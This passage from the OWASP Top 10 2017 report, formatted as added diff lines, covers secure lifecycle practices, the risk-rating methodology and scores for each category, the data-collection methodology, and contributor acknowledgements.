+                and the expected threat level. This should be supported by security specialists.
+
+              • Ensure that the application owner accepts remaining risks or provides additional resources.
+              • In each sprint, ensure security stories are created that include constraints added for non-functional
+
+                requirements.
+
+Deployment,   • Automate the secure deployment of the application, interfaces and all required components,
+Testing, and    including needed authorizations.
+
+   Rollout    • Test the technical functions and integration with the IT architecture and coordinate business tests.
+
+              • Create "use" and "abuse" test cases from technical and business perspectives.
+              • Manage security tests according to internal processes, the protection needs, and the assumed threat
+
+                level by the application.
+              • Put the application in operation and migrate from previously used applications if needed.
+
+              • Finalize all documentation, including the change management data base (CMDB) and security
+                architecture.
+
+ Operations   • Operations must include guidelines for the security management of the application (e.g. patch
+and Change      management).
+Management
+              • Raise the security awareness of users and manage conflicts about usability vs. security.
+
+              • Plan and manage changes, e.g. migrate to new versions of the application or other components like
+                OS, middleware, and libraries.
+
+              • Update all documentation, including in the CMDB and the security architecture, controls, and
+                countermeasures, including any runbooks or project documentation.
+
+Retiring      • Any required data should be archived. All other data should be securely wiped.
+Systems       • Securely retire the application, including deleting unused accounts and roles and permissions.
+              • Set your application’s state to retired in the CMDB.
+ +R Note About Risks 21
+
+It’s About the Risks that Weaknesses Represent
+
+The Risk Rating methodology for the Top 10 is based on the OWASP Risk Rating Methodology. For each Top 10 category,
+we estimated the typical risk that each weakness introduces to a typical web application by looking at common likelihood
+factors and impact factors for each common weakness. We then ordered the Top 10 according to those weaknesses that
+typically introduce the most significant risk to an application. These factors get updated with each new Top 10 release as
+things change and evolve.
+
+The OWASP Risk Rating Methodology defines numerous factors to help calculate the risk of an identified vulnerability.
+However, the Top 10 must talk about generalities, rather than specific vulnerabilities in real applications and APIs.
+Consequently, we can never be as precise as application owners or managers when calculating risks for their application(s).
+You are best equipped to judge the importance of your applications and data, what your threats are, and how your system
+has been built and is being operated.
+
+Our methodology includes three likelihood factors for each weakness (prevalence, detectability, and ease of exploit) and one
+impact factor (technical impact). The risk scales for each factor range from 1-Low to 3-High with terminology specific for each
+factor. The prevalence of a weakness is a factor that you typically don’t have to calculate. For prevalence data, we have been
+supplied prevalence statistics from a number of different organizations (as referenced in the Acknowledgements on page 25),
+and we have aggregated their data together to come up with a Top 10 likelihood of existence list by prevalence. This data
+was then combined with the other two likelihood factors (detectability and ease of exploit) to calculate a likelihood rating for
+each weakness. The likelihood rating was then multiplied by our estimated average technical impact for each item to come up
+with an overall risk ranking for each item in the Top 10 (the higher the result the higher the risk). Detectability, Ease of Exploit,
+and Impact were calculated from analyzing reported CVEs that were associated with each of the Top 10 categories.
+
+Note: This approach does not take the likelihood of the threat agent into account. Nor does it account for any of the various
+technical details associated with your particular application. Any of these factors could significantly affect the overall likelihood
+of an attacker finding and exploiting a particular vulnerability. This rating does not take into account the actual impact on your
+business. Your organization will have to decide how much security risk from applications and APIs the organization is willing
+to accept given your culture, industry, and regulatory environment. The purpose of the OWASP Top 10 is not to do this risk
+analysis for you.
+
+The following illustrates our calculation of the risk for A6:2017-Security Misconfiguration.
+
+Threat         Attack                         Security       Impacts
+Agents         Vectors                        Weakness
+
+  Application  Exploitability     Prevalence  Detectability     Technical  Business
+     Specific                                                              Specific
+                  EASY: 3      WIDESPREAD: 3    EASY: 3      MODERATE: 2
+
+                  3                3            3               2
+
+                                Average         *
+
+                                 = 3.0          = 6.0
++RF Details About Risk Factors 22
+
+Top 10 Risk Factor Summary
+
+The following table presents a summary of the 2017 Top 10 Application Security Risks, and the risk factors we have assigned
+to each risk. These factors were determined based on the available statistics and the experience of the OWASP Top 10
+team. To understand these risks for a particular application or organization, you must consider your own specific threat
+agents and business impacts. Even severe software weaknesses may not present a serious risk if there are no threat agents
+in a position to perform the necessary attack or the business impact is negligible for the assets involved.
+
+RISK                                Attack                 Security             Impacts             Score
+                                   Vectors                Weakness
+                    Threat    Exploitability  Prevalence                        Technical Business
+                    Agents       EASY: 3                         Detectability
+                                 EASY: 3
+A1:2017-              App     AVERAGE: 2      COMMON: 2      EASY: 3            SEVERE: 3  Specific App 8.0
+Injection           Specific  AVERAGE: 2
+                              AVERAGE: 2
+A2:2017-              App        EASY: 3      COMMON: 2      AVERAGE: 2         SEVERE: 3  Specific App 7.0
+Authentication      Specific     EASY: 3
+                              DIFFICULT: 1
+A3:2017-            App       AVERAGE: 2      WIDESPREAD: 3 AVERAGE: 2          SEVERE: 3  Specific App 7.0
+                              AVERAGE: 2
+Sens. Data Exposure Specific
+
+A4:2017-XML Exter-    App                     COMMON: 2        EASY: 3          SEVERE: 3  Specific App 7.0
+nal Entities (XXE)  Specific                                 AVERAGE: 2
+                                              COMMON: 2
+A5:2017-Broken        App                                                       SEVERE: 3  Specific App 6.0
+Access Control      Specific
+
+A6:2017-Security      App                     WIDESPREAD: 3  EASY: 3            MODERATE: 2 Specific App 6.0
+Misconfiguration    Specific
+
+A7:2017-Cross-Site    App                     WIDESPREAD: 3  EASY: 3            MODERATE: 2 Specific App 6.0
+Scripting (XSS)     Specific
+
+A8:2017-Insecure      App                     COMMON: 2      AVERAGE: 2         SEVERE: 3  Specific App 5.0
+Deserialization     Specific
+
+A9:2017-Vulnerable    App                     WIDESPREAD: 3 AVERAGE: 2          MODERATE: 2 Specific App 4.7
+Components          Specific
+
+A10:2017-Insufficient App                     WIDESPREAD: 3 DIFFICULT: 1        MODERATE: 2 Specific App 4.0
+Logging&Monitoring Specific
+
+Additional Risks to Consider
+
+The Top 10 covers a lot of ground, but there are many other risks you should consider and evaluate in your organization.
+Some of these have appeared in previous versions of the Top 10, and others have not, including new attack techniques that
+are being identified all the time. Other important application security risks (ordered by CWE-ID) that you should additionally
+consider include:
+
+• CWE-352: Cross-Site Request Forgery (CSRF)
+• CWE-400: Uncontrolled Resource Consumption ('Resource Exhaustion', 'AppDoS')
+• CWE-434: Unrestricted Upload of File with Dangerous Type
+• CWE-451: User Interface (UI) Misrepresentation of Critical Information (Clickjacking and others)
+• CWE-601: Unvalidated Forward and Redirects
+• CWE-799: Improper Control of Interaction Frequency (Anti-Automation)
+• CWE-829: Inclusion of Functionality from Untrusted Control Sphere (3rd Party Content)
+• CWE-918: Server-Side Request Forgery (SSRF)
++DAT Methodology and Data 23
+
+Overview
+
+At the OWASP Project Summit, active participants and community members decided on a vulnerability view, with up to two
+(2) forward looking vulnerability classes, with ordering defined partially by quantitative data, and partially by qualitative
+surveys.
+
+Industry Ranked Survey
+
+For the survey, we collected the vulnerability categories that had been previously identified as being “on the cusp” or were
+mentioned in feedback to 2017 RC1 on the Top 10 mailing list. We put them into a ranked survey and asked respondents to
+rank the top four vulnerabilities that they felt should be included in the OWASP Top 10 - 2017. The survey was open from
+Aug 2 – Sep 18, 2017. 516 responses were collected and the vulnerabilities were ranked.
+
+Rank Survey Vulnerability Categories                                                     Score
+  1 Exposure of Private Information ('Privacy Violation') [CWE-359]                      748
+  2 Cryptographic Failures [CWE-310/311/312/326/327]                                     584
+  3 Deserialization of Untrusted Data [CWE-502]                                          514
+  4 Authorization Bypass Through User-Controlled Key (IDOR* & Path Traversal) [CWE-639]  493
+  5 Insufficient Logging and Monitoring [CWE-223 / CWE-778]                              440
+
+Exposure of Private Information is clearly the highest-ranking vulnerability, but fits very easily as an additional emphasis into
+the existing A3:2017-Sensitive Data Exposure. Cryptographic Failures can fit within Sensitive Data Exposure. Insecure
+deserialization was ranked at number three, so it was added to the Top 10 as A8:2017-Insecure Deserialization after risk
+rating. The fourth ranked User-Controlled Key is included in A5:2017-Broken Access Control; it is good to see it rank highly
+on the survey, as there is not much data relating to authorization vulnerabilities. The number five ranked category in the
+survey is Insufficient Logging and Monitoring, which we believe is a good fit for the Top 10 list, which is why it has become
+A10:2017-Insufficient Logging & Monitoring. We have moved to a point where applications need to be able to define what
+may be an attack and generate appropriate logging, alerting, escalation and response.
+
+Public Data Call
+
+Traditionally, the data collected and analyzed was more along the lines of frequency data: how many vulnerabilities were
+found in tested applications. As is well known, tools traditionally report all instances found of a vulnerability and humans
+traditionally report a single finding with a number of examples. This makes it very difficult to aggregate the two styles of
+reporting in a comparable manner.
+
+For 2017, the incidence rate was calculated by how many applications in a given data set had one or more of a specific
+vulnerability type. The data from many larger contributors was provided in two views. The first was the traditional frequency
+style of counting every instance found of a vulnerability, while the second was the count of applications in which each
+vulnerability was found in (one or more times). While not perfect, this reasonably allows us to compare the data from Human
+Assisted Tools and Tool Assisted Humans. The raw data and analysis work is available in GitHub. We intend to expand on
+this with additional structure for future versions of the Top 10.
+
+We received 40+ submissions in the call for data, and because many were from the original data call that was focused on
+frequency, we were able to use data from 23 contributors covering ~114,000 applications. We used a one-year block of time
+where possible and identified by the contributor. The majority of applications are unique, though we acknowledge the
+likelihood of some repeat applications between the yearly data from Veracode. The 23 data sets used were either identified
+as tool assisted human testing or specifically provided incidence rate from human assisted tools. Anomalies in the selected
+data of 100%+ incidence were adjusted down to 100% max. To calculate the incidence rate, we calculated the percentage of
+the total applications there were found to contain each vulnerability type. The ranking of incidence was used for the
+prevalence calculation in the overall risk for ranking the Top 10.
++ACK Acknowledgements 24
+
+Acknowledgements to Data Contributors
+
+We’d like to thank the many organizations that contributed their vulnerability data to support the 2017 update:
+
+• ANCAP                       • Contrast Security           Services bv                      • Purpletalk
+
+• Aspect Security             • DDoS.com                    • Khallagh                       • Secure Network
+
+• AsTech Consulting           • Derek Weeks                 • Linden Lab                     • Shape Security
+
+• Atos                        • Easybss                     • M. Limacher IT                 • SHCP
+• Branding Brand              • Edgescan                      Dienstleistungen               • Softtek
+• Bugcrowd                    • EVRY                                                         • Synopsis
+• BUGemot                     • EZI                         • Micro Focus Fortify            • TCS
+• CDAC                        • Hamed                                                        • Vantage Point
+• Checkmarx                   • Hidden                      • Minded Security                • Veracode
+• Colegio LaSalle             • I4 Consulting                                                • Web.com
+                              • iBLISS Seguran̤a &          • National Center for
+  Monteria                                                    Cyber Security
+• Company.com                   Intelig̻encia                 Technology
+• ContextIS                   • ITsec Security
+                                                            • Network Test Labs Inc.
+
+                                                            • Osampa
+
+                                                            • Paladion Networks
+
+For the first time, all the data contributed to a Top 10 release, and the full list of contributors is publicly available.
+
+Acknowledgements to Individual Contributors
+
+We’d like to thank the individual contributors who spent many hours collectively contributing to the Top 10 in GitHub:
+
+• ak47gen            • drwetter              • ilatypov                 • neo00              • starbuck3000
+
+• alonergan          • dune73                • irbishop                 • nickthetait        • stefanb
+
+• ameft              • ecbftw                • itscooper                • ninedter           • sumitagarwalusa
+
+• anantshri          • einsweniger           • ivanr                    • ossie-git          • taprootsec
+
+• bandrzej           • ekobrin               • jeremylong               • PauloASilva        • tghosth
+
+• bchurchill         • eoftedal              • jhaddix                  • PeterMosmans       • TheJambo
+
+• binarious          • frohoff               • jmanico                  • pontocom           • thesp0nge
+
+• bkimminich         • fzipi                 • joaomatosf               • psiinon            • toddgrotenhuis
+
+• Boberski           • gebl                  • jrmithdobbs              • pwntester          • troymarshall
+
+• borischen          • Gilc83                • jsteven                  • raesene            • tsohlacol
+
+• Calico90           • gilzow                • jvehent                  • riramar            • vdbaan
+
+• chrish             • global4g              • katyanton                • ruroot             • yohgaki
+
+• clerkendweller     • grnd                  • kerberosmansour          • securestep9
+
+• D00gs              • h3xstream             • koto                     • securitybits
+
+• davewichers        • hiralph               • m8urnett                 • SPoint42
+
+• drkknight          • HoLyVieR              • mwcoates                 • sreenathsasikumar
+
+And everyone else who provided feedback via Twitter, email, and other means.
+
+We would be remiss not to mention that Dirk Wetter, Jim Manico, and Osama Elnaggar have provided extensive assistance.
+Also, Chris Frohoff and Gabriel Lawrence provided invaluable support in the writing of the new A8:2017-Insecure
+Deserialization risk.
+
